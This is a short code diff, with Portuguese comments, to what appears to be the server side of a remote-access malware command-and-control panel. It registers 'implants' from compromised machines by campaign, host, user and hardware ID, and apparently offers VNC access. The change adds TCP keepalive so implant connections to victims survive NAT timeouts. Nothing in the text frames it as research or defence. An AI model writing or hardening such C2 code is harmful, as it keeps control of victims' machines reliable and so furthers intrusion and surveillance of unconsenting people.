@@ -9,6 +9,7 @@ Comportamento (protocolo pull): o implant conecta, manda o quadro REG|
 
 import asyncio
 import json
+import socket as socketlib
 import struct
 
 from . import db, state, vnc
@@ -70,6 +71,12 @@ async def handle_implant(reader: asyncio.StreamReader,
         host_id = db.upsert_host(campaign, data.get("hw", ""),
                                  data.get("host", ""), data.get("user", ""))
         session_id = db.new_session(host_id, peer)
+        # keepalive TCP: NAT do provedor derruba conexões idle
+        sock = writer.get_extra_info("socket")
+        sock.setsockopt(socketlib.SOL_SOCKET, socketlib.SO_KEEPALIVE, 1)
+        if hasattr(socketlib, "TCP_KEEPIDLE"):
+            sock.setsockopt(socketlib.IPPROTO_TCP, socketlib.TCP_KEEPIDLE, 15)
+            sock.setsockopt(socketlib.IPPROTO_TCP, socketlib.TCP_KEEPINTVL, 5)
         print(f"[+] implant registrado: {campaign} {data.get('host')}"
               f"\\{data.get('user')} hw={data.get('hw')} (host_id={host_id})")
         state.ui_event.set()
